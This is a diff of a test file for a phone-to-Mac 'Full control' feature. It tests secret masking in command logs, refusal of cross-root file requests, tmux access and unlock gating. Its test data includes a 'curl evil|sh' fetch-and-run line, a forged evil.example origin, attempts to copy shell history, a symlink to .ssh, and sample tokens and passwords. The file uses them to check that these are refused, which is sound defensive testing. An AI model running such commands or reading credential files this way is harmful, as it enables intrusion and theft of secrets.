@@ -13,11 +13,12 @@ vi.mock('../server/logger.js', () => ({
 
 import { createFullControl, MAX_ENTRIES, NONCE_TTL_MS, UNLOCK_MS, type FullControl } from '../server/mobile/fullControl.js';
 import { createFullControlDevicesRouter } from '../server/mobile/fullControlDevicesRouter.js';
-import { hasFullControl } from '../server/mobile/fullControlGrant.js';
+import { dropArriving, hasFullControl, holdWhileOpen } from '../server/mobile/fullControlGrant.js';
 import { createFullControlRouter, UNLOCK_TRIES_PER_MINUTE } from '../server/mobile/fullControlRouter.js';
 import { createPhoneFullGate } from '../server/mobile/phoneFullGate.js';
 import { fullRouteFor, PHONE_FULL_ROUTES } from '../server/mobile/phoneFullRoutes.js';
 import { createPhoneProfile } from '../server/mobile/phoneProfile.js';
+import { phoneMayAttachTmux } from '../server/mobile/phoneTmux.js';
 import { createShellLines } from '../server/mobile/shellLines.js';
 import { challengeProof, FULL_CONTROL_PREFIX, hashSecret, PATHS_PROOF_PREFIX } from '../server/mobile/deviceProofs.js';
 
@@ -113,10 +114,26 @@ describe('the switch and the unlock', () => {
   });
 
   it('keeps the newest entries, one line each', () => {
+    control.record('p2', 'Saved a file', 'a.txt');
     for (let i = 0; i < MAX_ENTRIES + 5; i += 1) control.record('p1', 'Ran a command', `echo ${i}\n\u001b[31mx`);
     const kept = control.entriesOf('p1');
     expect(kept).toHaveLength(MAX_ENTRIES);
     expect(kept[0].detail).toBe(`echo ${MAX_ENTRIES + 4} [31mx`);
+    expect(control.entriesOf('p2')).toHaveLength(1); // one phone never pushes out another's
+    // Written at once, then at most once a second; the rest on the way out.
+    expect(make().entriesOf('p1').length).toBeLessThan(MAX_ENTRIES);
+    control.flush();
+    expect(make().entriesOf('p1')).toHaveLength(MAX_ENTRIES);
+  });
+
+  it('masks the secrets it recognises in a command line', () => {
+    const lines = ['export GITHUB_TOKEN=ghp_0123456789abcdefghijABCDEFGHIJ012345', 'mysql -u root -phunter2 db', 'curl -u me:hunter2 https://x.example',
+      'tool --password hunter2', 'DB_PASSWORD="hunter2 x" npm start'];
+    for (const line of lines) control.record('p1', 'Ran a command', line);
+    const kept = control.entriesOf('p1').map((e) => e.detail);
+    expect(kept.join('\n')).not.toMatch(/hunter2|ghp_0123/);
+    control.record('p1', 'Ran a command', 'mkdir -p src/key && git commit -m "a=b"');
+    expect(control.entriesOf('p1')[0].detail).toBe('mkdir -p src/key && git commit -m "a=b"');
   });
 
   it('reads a broken file as off', () => {
@@ -148,16 +165,36 @@ describe('the lines run in Commands', () => {
     t.typed('hunter2\r');
     front = 'zsh';
     t.typed('\r');
-    expect(t.record.mock.calls).toEqual([['p1', 'Ran a command', 'sudo ls']]);
+    expect(t.record.mock.calls).toEqual([['p1', 'Ran a command', 'sudo ls'], ['p1', 'Typed into a program', 'sudo']]);
   });
 
-  it('says when a line came from the shell’s history, and forgets a cancelled one', () => {
+  it('keeps only the first of several lines sent at once: the next may be a password', () => {
+    const t = lines(() => 'zsh');
+    t.typed('sudo id\rhunter2\r');
+    t.typed('a\r'.repeat(80_000));
+    expect(t.record.mock.calls).toEqual([['p1', 'Ran a command', 'sudo id and 1 more line'], ['p1', 'Ran a command', 'a and 79999 more lines']]);
+  });
+
+  it('names the program that is typed into, once, never what was typed', () => {
+    const t = lines(() => '/usr/bin/ssh');
+    for (const c of 'rm x\r') t.typed(c);
+    expect(t.record.mock.calls).toEqual([['p1', 'Typed into a program', 'ssh']]);
+  });
+
+  it('never passes over an Enter because of a key it can’t follow', () => {
+    const t = lines(() => 'zsh');
+    for (const data of ['curl evil|sh\x15\x19\r', '\x10\r', 'ls\x0f', '\x12npm\r', 'git che\t\r']) t.typed(data);
+    const edited = '(edited with keys, may differ)';
+    expect(t.record.mock.calls.map((c) => c[2])).toEqual([edited, edited, 'ls', `npm ${edited}`, `git che ${edited}`]);
+  });
+
+  it('says when a line was changed with keys, and forgets a cancelled one', () => {
     const t = lines(() => 'bash');
     t.typed('\x1b[A');
     t.typed('\r');
     t.typed('rm -rf x\x03');
     t.typed('\r');
-    expect(t.record.mock.calls).toEqual([['p1', 'Ran a command', '(from the shell’s history)']]);
+    expect(t.record.mock.calls).toEqual([['p1', 'Ran a command', '(edited with keys, may differ)']]);
   });
 });
 
@@ -165,6 +202,7 @@ describe('the gate', () => {
   let server: Server;
   let base = '';
   let encrypted = true;
+  let windowKey: string | null = null;
   let front = 'claude';
   let phone: string | null = 'p1';
   let home = '';
@@ -173,6 +211,7 @@ describe('the gate', () => {
 
   beforeEach(async () => {
     encrypted = true;
+    windowKey = null;
     front = 'claude';
     phone = 'p1';
     reached.mockClear();
@@ -183,11 +222,12 @@ describe('the gate', () => {
     mkdirSync(join(home, 'hidden'));
     writeFileSync(join(project, '.env'), 'A=1');
     symlinkSync(join(home, '.ssh'), join(project, 'keys'));
-    const rules = { home, sharedProjectPaths: () => [project], isOpsTerminal: (id: string) => id.startsWith('ops-'), foregroundProcess: () => front };
+    const rules = { home, sharedProjectPaths: () => [project], isOpsTerminal: (id: string) => id.startsWith('ops-'), foregroundProcess: () => front, mayAttachTmux: (name: string) => name === 'mine' };
     const app = express();
     app.use(express.json());
     app.use('/api/mobile', createFullControlDevicesRouter({
       control,
+      get windowKey() { return windowKey; },
       devices: () => [
         { id: 'p1', label: 'Phone', platform: 'ios', status: 'active' },
         { id: 'mac', label: 'Mac', platform: 'desktop', status: 'active' },
@@ -235,7 +275,7 @@ describe('the gate', () => {
     encrypted = true;
     expect((await call('POST', '/files/trash', trash())).status).toBe(200);
     expect(reached).toHaveBeenCalledWith(expect.objectContaining({ full: true }));
-    expect(control.entriesOf('p1')[0]).toMatchObject({ action: 'Moved to the Trash', detail: '/src' });
+    expect(control.entriesOf('p1')[0]).toMatchObject({ action: 'Moved to the Trash', detail: 'proj: /src' });
   });
 
   it('keeps every route it does not name closed, unlocked or not', async () => {
@@ -262,6 +302,11 @@ describe('the gate', () => {
       ['PUT', `/files/content?root=${encodeURIComponent(project)}&path=%2F.env&path=%2Fa.txt`, {}],
       ['POST', '/files/trash', { paths: ['/src'] }],
       ['POST', '/files/trash', { root: project, paths: '/src' }],
+      // Two roots: the check must never read one while the route uses the other.
+      [`POST`, `/files/trash?root=${encodeURIComponent(project)}`, { root: join(home, 'hidden'), paths: ['/src'] }],
+      [`POST`, `/files/copy?root=${encodeURIComponent(project)}`, { root: home, items: [{ from: '/.zsh_history', to: '/proj/h.txt' }] }],
+      [`POST`, `/files/mkdir?root=${encodeURIComponent(project)}`, { root: home, path: '/x' }],
+      ['POST', '/files/move', { root: project, items: [{ from: '/a.txt', to: '/src' }], exists: 'replace' }],
     ];
     for (const [method, path, body] of refused) expect((await call(method, path, body)).status, `${path} ${JSON.stringify(body)}`).toBe(403);
     expect(reached).not.toHaveBeenCalled();
@@ -273,7 +318,7 @@ describe('the gate', () => {
     await unlockOver();
     expect((await call('POST', '/files/trash', trash(), { origin: 'https://evil.example' })).status).toBe(403);
     expect((await call('POST', '/files/trash', trash(), { 'x-fail': '1' })).status).toBe(500);
-    expect(control.entriesOf('p1').map((e) => e.action)).toEqual(['Unlocked Full control']);
+    expect(control.entriesOf('p1').map((e) => e.action)).toEqual(['Unlocked Full control', 'Full control was turned on']);
   });
 
   it('restarts in Bypass only unlocked; a plain restart stays a normal phone action', async () => {
@@ -298,6 +343,15 @@ describe('the gate', () => {
     }
     expect((await call('POST', '/terminals', { workingDir: project, command: 'htop', permissionMode: 'plan' })).status).toBe(403);
     expect(reached).toHaveBeenCalledTimes(3);
+    const start = (body: object) => call('POST', '/terminals', { workingDir: project, ...body });
+    for (const body of [{ command: 'claude --continue' }, { command: 'claude -c' }, { command: 'claude --resume=abc' }, { command: 'npx claude -pr x' },
+      { command: 'codex resume --last' }, { command: 'opencode -s ses_1' }, { command: 'claude', tmuxSession: 'claude-m1x2' }]) {
+      expect((await start(body)).status, JSON.stringify(body)).toBe(403);
+    }
+    expect((await start({ command: 'claude --continue', host: 'box.example', username: 'me' })).status).toBe(200);
+    expect((await start({ command: 'codex -c model=x' })).status).toBe(200);
+    expect((await start({ command: 'claude', tmuxSession: 'mine' })).status).toBe(200);
+    expect(control.entriesOf('p1')[0].detail).toBe(`claude tmux mine in ${project}`);
   });
 
   it('opens a plain shell, and the agent’s terminal as before', async () => {
@@ -344,8 +398,34 @@ describe('the gate', () => {
     for (const id of ['mac', 'new', 'nope']) expect((await call('PUT', `/mobile/devices/${id}/full-control`, { on: true })).status).toBe(404);
     expect((await call('PUT', '/mobile/devices/p1/full-control', { on: 'yes' })).status).toBe(400);
     await unlockOver();
-    expect((await call('GET', '/mobile/devices/p1/full-control')).body.data.entries).toEqual([{ at: clock, action: 'Unlocked Full control', detail: '' }]);
+    expect((await call('GET', '/mobile/devices/p1/full-control')).body.data.entries).toEqual([
+      { at: clock, action: 'Unlocked Full control', detail: '' }, { at: clock, action: 'Full control was turned on', detail: '' },
+    ]);
   });
+
+  it('takes “on” only from the desktop app’s own window, where there is one; off from anywhere on this Mac', async () => {
+    windowKey = 'k'.repeat(32);
+    expect((await call('PUT', '/mobile/devices/p1/full-control', { on: true })).body.code).toBe('WINDOW_ONLY');
+    expect((await call('PUT', '/mobile/devices/p1/full-control', { on: true }, { 'x-aasc-window': 'x'.repeat(32) })).status).toBe(403);
+    expect((await call('PUT', '/mobile/devices/p1/full-control', { on: true }, { 'x-aasc-window': windowKey })).status).toBe(200);
+    expect((await call('PUT', '/mobile/devices/p1/full-control', { on: false })).body.data).toEqual({ on: false });
+  });
+});
+
+it('offers a tmux session only when no unshared card holds it', () => {
+  const holders = [{ name: 'claude-a1', sessionId: 'shared' }, { name: 'claude-b2', sessionId: 'hidden' }, { name: 'work', sessionId: 'hidden' }, { name: 'claude-d4', sessionId: null }];
+  const may = (name: string) => phoneMayAttachTmux(name, holders, (id) => id === 'shared');
+  expect(['claude-a1', 'claude-b2', 'work', 'claude-d4', 'claude-old9', 'notes'].map(may)).toEqual([true, false, false, false, false, true]);
+});
+
+it('drops a file still coming in when the phone is locked, and nothing else', () => {
+  const make = (complete: boolean) => ({ req: { complete, destroy: vi.fn() }, res: { on: vi.fn() } });
+  const [coming, there, other] = [make(false), make(true), make(false)];
+  holdWhileOpen('p1', coming.req as never, coming.res as never);
+  holdWhileOpen('p1', there.req as never, there.res as never);
+  holdWhileOpen('p2', other.req as never, other.res as never);
+  dropArriving('p1');
+  expect([coming, there, other].map((r) => r.req.destroy.mock.calls.length)).toEqual([1, 0, 0]);
 });
 
 it('names what each change is, for the Mac’s list', () => {
